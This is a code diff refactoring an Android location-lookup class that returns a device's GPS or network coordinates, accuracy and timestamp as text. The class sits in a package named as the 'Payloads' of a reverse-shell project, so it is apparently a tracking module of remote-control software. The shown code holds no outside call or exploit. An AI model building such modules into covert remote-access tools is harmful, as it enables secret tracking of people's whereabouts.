@@ -1,146 +1,65 @@
 package com.example.reverseshell2.Payloads;
 
-import android.app.Activity;
+import android.Manifest;
 import android.content.Context;
+import android.content.pm.PackageManager;
 import android.location.Location;
-import android.location.LocationListener;
 import android.location.LocationManager;
-import android.os.Bundle;
-import android.util.Log;
 
-
-import static android.content.Context.LOCATION_SERVICE;
+import androidx.core.content.ContextCompat;
 
 public class locationManager {
 
+    private final Context context;
 
-    Context context;
-    Activity activity;
-
-    LocationManager mLocationManager;
-    boolean isGPSEnabled = false;
-    boolean isNetworkEnabled = false;
-    Location location;
-
-    Double latitude;
-    Double longitude;
-
-    public locationManager(Context context,Activity activity) {
+    public locationManager(Context context) {
         this.context = context;
-        this.activity = activity;
-    }
-
-    public void location_init() {
-        mLocationManager = (LocationManager) context.getSystemService(LOCATION_SERVICE);
-        isGPSEnabled = mLocationManager.isProviderEnabled(LocationManager.GPS_PROVIDER);
-        isNetworkEnabled = mLocationManager.isProviderEnabled(LocationManager.NETWORK_PROVIDER);
-    }
-
-
-    public void getNetworkLocation() {
-        mLocationManager.requestLocationUpdates(LocationManager.NETWORK_PROVIDER, 1000 * 60 * 1, 10, new LocationListener() {
-            @Override
-            public void onLocationChanged(Location location) {}
-
-            @Override
-            public void onStatusChanged(String s, int i, Bundle bundle) {}
-
-            @Override
-            public void onProviderEnabled(String s) {}
-
-            @Override
-            public void onProviderDisabled(String s) {}
-        });
-
-        if (mLocationManager != null) {
-            location = mLocationManager.getLastKnownLocation(LocationManager.NETWORK_PROVIDER);
-
-            if (location != null) {
-                latitude = location.getLatitude();
-                longitude = location.getLongitude();
-            }
-        }
-    }
-
-    public void getGPSLocation() {
-        activity.runOnUiThread(new Runnable() {
-            @Override
-            public void run() {
-        mLocationManager.requestLocationUpdates(
-                LocationManager.GPS_PROVIDER, 1000 * 60 * 1, 10, new LocationListener() {
-                    @Override
-                    public void onLocationChanged(Location location) {}
-
-                    @Override
-                    public void onStatusChanged(String s, int i, Bundle bundle) {}
-
-                    @Override
-                    public void onProviderEnabled(String s) {}
-
-                    @Override
-                    public void onProviderDisabled(String s) {}
-                });
-            }
-        });
-
-        if (mLocationManager != null) {
-            location = mLocationManager.getLastKnownLocation(LocationManager.GPS_PROVIDER);
-
-            if (location != null) {
-                latitude = location.getLatitude();
-                longitude = location.getLongitude();
-            }
-        }
-
     }
 
     public String getLocation() {
-
-        String result = "";
-        String lat = "";
-        String lon = "";
-        String whichOne="";
-        location_init();
-
-        if (isNetworkEnabled && isGPSEnabled) {
-            getGPSLocation();
-            whichOne="GPS Location\n";
-            if (latitude != null && longitude != null) {
-                 lat = latitude.toString() + "\n";
-                 lon = longitude.toString() + "\n";
-                Log.d("lot3", lat);
+        StringBuilder result = new StringBuilder();
+        try {
+            if (ContextCompat.checkSelfPermission(context, Manifest.permission.ACCESS_FINE_LOCATION) != PackageManager.PERMISSION_GRANTED
+                    && ContextCompat.checkSelfPermission(context, Manifest.permission.ACCESS_COARSE_LOCATION) != PackageManager.PERMISSION_GRANTED) {
+                return "Location permission not granted\n";
             }
-
-        } else if (isGPSEnabled) {
-            getGPSLocation();
-            whichOne="GPS Location\n";
-            if (latitude != null && longitude != null) {
-                 lat = latitude.toString() + "\n";
-                 lon = longitude.toString() + "\n";
-                Log.d("lot1", lat);
+            LocationManager mLocationManager = (LocationManager) context.getSystemService(Context.LOCATION_SERVICE);
+            if (mLocationManager == null) {
+                return "Location service unavailable\n";
             }
+            boolean gpsEnabled = mLocationManager.isProviderEnabled(LocationManager.GPS_PROVIDER);
+            boolean networkEnabled = mLocationManager.isProviderEnabled(LocationManager.NETWORK_PROVIDER);
 
-        } else if (isNetworkEnabled) {
-            activity.runOnUiThread(new Runnable() {
-                @Override
-                public void run() {
-                    getNetworkLocation();
+            Location best = null;
+            if (gpsEnabled) {
+                Location location = mLocationManager.getLastKnownLocation(LocationManager.GPS_PROVIDER);
+                if (location != null && (best == null || location.getTime() > best.getTime())) {
+                    best = location;
+                    result.append("GPS Location\n");
                 }
-            });
-            whichOne="Network Location\n";
-            if (latitude != null && longitude != null) {
-                 lat = latitude.toString() + "\n";
-                 lon = longitude.toString() + "\n";
-                Log.d("lot2", lat);
             }
+            if (networkEnabled) {
+                Location location = mLocationManager.getLastKnownLocation(LocationManager.NETWORK_PROVIDER);
+                if (location != null && (best == null || location.getTime() > best.getTime())) {
+                    best = location;
+                    result.setLength(0);
+                    result.append("Network Location\n");
+                }
+            }
+
+            if (best != null) {
+                result.append("Latitude is ").append(best.getLatitude()).append("\n");
+                result.append("Longitude is ").append(best.getLongitude()).append("\n");
+                result.append("Accuracy is ").append(best.getAccuracy()).append(" meters\n");
+                result.append("Time: ").append(new java.util.Date(best.getTime())).append("\n");
+            } else {
+                result.append("Not able to get Location, GPS and Network location are disabled or have no fix\n");
+            }
+        } catch (SecurityException e) {
+            return "Permission denied: " + e.getMessage() + "\n";
+        } catch (Exception e) {
+            return "Location error: " + e.getMessage() + "\n";
         }
-        if(!lat.isEmpty() && !lon.isEmpty()){
-            result = whichOne+"Latitude is "+lat+"Longitude is "+lon;
-        }else{
-            result = "Not able to get Network Location and GPS is disbled\n";
-        }
-        return result;
+        return result.toString();
     }
-
-
 }
